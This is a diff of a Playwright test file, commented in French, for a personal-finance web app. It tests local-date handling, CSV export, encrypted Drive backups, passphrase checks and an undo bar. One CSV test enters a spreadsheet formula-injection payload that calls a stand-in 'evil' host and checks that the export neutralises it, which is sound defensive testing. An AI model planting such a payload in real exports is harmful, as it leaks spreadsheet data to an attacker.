@@ -8,7 +8,7 @@ const { chromium } = require('playwright');
 
 const ROOT = path.join(__dirname, '..');
 const TYPES = { '.html': 'text/html; charset=utf-8', '.js': 'text/javascript', '.json': 'application/json', '.webmanifest': 'application/manifest+json', '.svg': 'image/svg+xml', '.png': 'image/png' };
-const today = new Date().toISOString().slice(0, 10);
+const today = new Intl.DateTimeFormat('en-CA', { timeZone: 'Africa/Kinshasa' }).format(new Date());   // jour LOCAL du contexte de test (Kinshasa), pas le jour UTC
 const flat = s => s.replace(/\s/g, '');   // retire les espaces insécables de l'affichage des montants
 
 let server, base, browser;
@@ -225,7 +225,7 @@ test('Drive : sauvegarde chiffrée, illisible sans la bonne phrase secrète', as
   const drive = fakeDrive();
   const a = await openWithDrive(drive);
   await scenario(a.p);
-  await a.p.fill('#pass', 'ma phrase');
+  await a.p.fill('#pass', 'ma phrase'); await a.p.fill('#pass2', 'ma phrase');
   await a.p.click('#dsave'); await bstatus(a.p, /chiffrée/);
   assert.ok(!drive.text.includes('Rawbank'));
   assert.equal(JSON.parse(drive.text).enc, 1);
@@ -723,4 +723,144 @@ test('catégories : interface mobile 390 px, clair et sombre, cibles ≥ 44 px, 
     if (process.env.GNS_SHOTS) await p.locator('#settings').screenshot({ path: path.join(process.env.GNS_SHOTS, `cats-${scheme}-mobile.png`) });
     await ctx.close();
   }
+});
+
+/* ---------- Exactitude : jour local, CSV, restauration chiffrée, phrase secrète, annulation ---------- */
+
+test('jour local : à 00:30 en Afrique/Lubumbashi (22:30 UTC), la date, le mois et la naissance max sont ceux du jour local', async () => {
+  const ctx = await browser.newContext({ timezoneId: 'Africa/Lubumbashi' });
+  await ctx.clock.install({ time: new Date('2026-03-01T22:30:00Z') });
+  const p = await open(ctx, null, { onboarding: true });
+  assert.equal(await p.getAttribute('#obirth', 'max'), '2026-03-02');   // avant la correction : 2026-03-01
+  await skipOnboarding(p);
+  assert.equal(await p.inputValue('#date'), '2026-03-02');
+  assert.equal(await p.inputValue('#month'), '2026-03');
+  await addAccount(p, { kind: 'cash', prov: 'Portefeuille', name: 'Caisse', bal: 50, cur: 'USD' });
+  await addTx(p, { type: 'exp', acc: 'Caisse', amount: 5 });
+  assert.match(await p.innerText('#list'), /02\/03\/2026/);
+  assert.deepEqual(p.errors, []);
+  await ctx.close();
+});
+
+test('jour local : le champ date et le mois suivent le passage de minuit quand l\'application revient au premier plan', async () => {
+  const ctx = await browser.newContext({ timezoneId: 'Africa/Lubumbashi' });
+  await ctx.clock.install({ time: new Date('2026-03-31T21:30:00Z') });   // 23:30 le 31 mars
+  const p = await open(ctx);
+  assert.equal(await p.inputValue('#date'), '2026-03-31');
+  assert.equal(await p.inputValue('#month'), '2026-03');
+  await p.evaluate(() => { Object.defineProperty(document, 'visibilityState', { configurable: true, get: () => 'hidden' }); document.dispatchEvent(new Event('visibilitychange')); });
+  await ctx.clock.setSystemTime(new Date('2026-03-31T22:10:00Z'));   // 00:10 le 1er avril
+  await p.evaluate(() => { Object.defineProperty(document, 'visibilityState', { configurable: true, get: () => 'visible' }); document.dispatchEvent(new Event('visibilitychange')); });
+  assert.equal(await p.inputValue('#date'), '2026-04-01');
+  assert.equal(await p.inputValue('#month'), '2026-04');
+  await ctx.close();
+});
+
+test('CSV copié : formule neutralisée, séparateur point-virgule mémorisé', async () => {
+  const ctx = await browser.newContext({ permissions: ['clipboard-read', 'clipboard-write'] }); const p = await open(ctx);
+  await addAccount(p, { kind: 'bank', prov: 'Rawbank', name: 'Rawbank USD', bal: 500, cur: 'USD' });
+  await p.click('#tExp'); await p.fill('#amount', '12.5'); await p.fill('#note', '=HYPERLINK("http://evil/?"&A1,"x")'); await p.click('#f button.primary'); await idle(p);
+  await p.click('#csv');
+  let csv = await p.evaluate(() => navigator.clipboard.readText());
+  assert.match(csv, /,12\.5,"'=HYPERLINK\(""http:\/\/evil\/\?""&A1,""x""\)"/);
+  await p.selectOption('#csvSep', ';'); await idle(p);
+  await p.click('#csv');
+  csv = await p.evaluate(() => navigator.clipboard.readText());
+  assert.match(csv, /^date;type;/);
+  assert.match(csv, /;12,5;"'=HYPERLINK\(""http:\/\/evil\/\?""&A1,""x""\)"/);
+  await p.reload(); await p.waitForFunction(() => document.getElementById('local').textContent.length > 0);
+  assert.equal(await p.inputValue('#csvSep'), ';');
+  await ctx.close();
+});
+
+test('assistant : restaurer une sauvegarde CHIFFRÉE (phrase visible, mauvaise phrase refusée, nouvelle tentative)', async () => {
+  const ctx = await browser.newContext({ acceptDownloads: true }); const a = await open(ctx);
+  await scenario(a);
+  await a.fill('#pass', 'phrase secrète'); await a.fill('#pass2', 'phrase secrète');
+  const [dl] = await Promise.all([a.waitForEvent('download'), a.click('#bak')]);
+  const file = path.join(os.tmpdir(), 'gns-e2e-enc-' + Date.now() + '.json'); await dl.saveAs(file);
+  assert.equal(JSON.parse(fs.readFileSync(file, 'utf8')).enc, 1);
+
+  const ctx2 = await browser.newContext(); const q = await open(ctx2, null, { onboarding: true });
+  assert.equal(await q.locator('#onb').isVisible(), true);
+  await q.setInputFiles('#rstf', file);
+  await q.waitForSelector('#onbPass', { state: 'visible' });   // dans le dialogue, pas derrière
+  assert.match(await q.innerText('#onbRErr'), /chiffrée/);
+  await q.fill('#onbPass', 'mauvaise'); await q.press('#onbPass', 'Enter');
+  await q.waitForFunction(() => /incorrecte/.test(document.getElementById('onbRErr').textContent));
+  assert.equal(await q.locator('#onbRErr').isVisible(), true);
+  assert.equal(await q.locator('#onb').isVisible(), true);
+  await q.fill('#onbPass', 'phrase secrète'); await q.press('#onbPass', 'Enter');
+  await q.waitForFunction(() => document.getElementById('onb').hidden);
+  await expectScenario(q);
+  await ctx.close(); await ctx2.close(); fs.unlinkSync(file);
+});
+
+test('assistant : un fichier invalide affiche une erreur visible dans le dialogue', async () => {
+  const ctx = await browser.newContext(); const p = await open(ctx, null, { onboarding: true });
+  const f = path.join(os.tmpdir(), 'gns-e2e-bad-' + Date.now() + '.json'); fs.writeFileSync(f, 'pas du json');
+  await p.setInputFiles('#rstf', f);
+  await p.waitForFunction(() => document.getElementById('onbErr1').textContent.length > 0);
+  assert.equal(await p.locator('#onbErr1').isVisible(), true);
+  assert.equal(await p.locator('#onb').isVisible(), true);
+  await ctx.close(); fs.unlinkSync(f);
+});
+
+test('phrase secrète : confirmation exigée, vérification avant envoi, jamais d\'envoi en clair ensuite', async () => {
+  const drive = fakeDrive();
+  const a = await openWithDrive(drive);
+  await scenario(a.p);
+  // (a) deux saisies différentes : rien n'est envoyé
+  await a.p.fill('#pass', 'abc123'); await a.p.fill('#pass2', 'abc124');
+  await a.p.click('#dsave'); await bstatus(a.p, /ne sont pas identiques/);
+  assert.equal(drive.writes, 0);
+  // (b) la relecture (déchiffrement) échoue : rien n'est envoyé
+  await a.p.fill('#pass2', 'abc123');
+  await a.p.evaluate(() => { window.__dec = GNSCrypto.decrypt; GNSCrypto.decrypt = async () => { throw new Error('bad-passphrase'); }; });
+  await a.p.click('#dsave'); await bstatus(a.p, /Vérification du chiffrement impossible/);
+  assert.equal(drive.writes, 0);
+  await a.p.evaluate(() => { GNSCrypto.decrypt = window.__dec; });
+  await a.p.click('#dsave'); await bstatus(a.p, /chiffrée/);
+  assert.equal(drive.writes, 1); assert.equal(JSON.parse(drive.text).enc, 1);
+  // (c) phrase vidée : la sauvegarde automatique se met en pause, rien en clair
+  await a.p.fill('#pass2', ''); await a.p.fill('#pass', '');
+  await addTx(a.p, { type: 'exp', acc: 'Rawbank USD', amount: 3 });
+  await a.p.waitForFunction(() => /en pause/.test(document.getElementById('dstate').textContent));
+  await new Promise(r => setTimeout(r, 600));
+  assert.equal(drive.writes, 1); assert.equal(JSON.parse(drive.text).enc, 1);
+  // l'information survit au rechargement (la phrase, non) : envoi manuel refusé
+  await a.p.reload(); await a.p.waitForFunction(() => document.getElementById('local').textContent.length > 0);
+  await a.p.waitForFunction(() => !document.getElementById('encOffW').hidden);
+  await a.p.click('#dsave'); await bstatus(a.p, /sont chiffrées mais la phrase secrète est vide/);
+  assert.equal(drive.writes, 1); assert.equal(JSON.parse(drive.text).enc, 1);
+  // sortie explicite : « Ne plus chiffrer »
+  await a.p.click('#encOff'); await bstatus(a.p, /ne seront plus chiffrées/);
+  await a.p.click('#dsave'); await bstatus(a.p, /existe déjà|envoyée/);
+  await a.ctx.close();
+});
+
+test('suppression d\'une opération : barre « Annuler » (8 s), libellés accessibles uniques', async () => {
+  const ctx = await browser.newContext(); const p = await open(ctx);
+  await addAccount(p, { kind: 'bank', prov: 'Rawbank', name: 'Rawbank USD', bal: 500, cur: 'USD' });
+  await addTx(p, { type: 'exp', acc: 'Rawbank USD', amount: 7 });
+  await addTx(p, { type: 'exp', acc: 'Rawbank USD', amount: 9 });
+  const labels = await p.locator('#list button.ghost').evaluateAll(b => b.map(x => x.getAttribute('aria-label')));
+  assert.equal(labels.length, 2); assert.equal(new Set(labels).size, 2);
+  assert.ok(labels.every(l => /Supprimer l'opération/.test(l)) && labels.some(l => /9,00/.test(l)) && labels.some(l => /7,00/.test(l)));
+  assert.equal(await p.locator('#delBar').isVisible(), false);
+  await p.locator('#list button.ghost').first().click(); await idle(p);
+  assert.equal(await p.locator('#list li.tx').count(), 1);
+  assert.equal(await p.locator('#delBar').isVisible(), true);
+  assert.match(await p.innerText('#delBar'), /Opération supprimée/);
+  assert.equal(await p.getAttribute('#delBar', 'aria-live'), 'polite');
+  await p.click('#delUndo'); await idle(p);
+  assert.equal(await p.locator('#list li.tx').count(), 2);
+  assert.equal(await p.locator('#delBar').isVisible(), false);
+  await p.reload(); await p.waitForFunction(() => document.getElementById('accs').children.length === 1);
+  assert.equal(await p.locator('#list li.tx').count(), 2);
+  // sans action, la barre disparaît après ~8 s et la suppression reste effective
+  await p.locator('#list button.ghost').first().click(); await idle(p);
+  await p.waitForSelector('#delBar', { state: 'hidden', timeout: 12000 });
+  assert.equal(await p.locator('#list li.tx').count(), 1);
+  await ctx.close();
 });
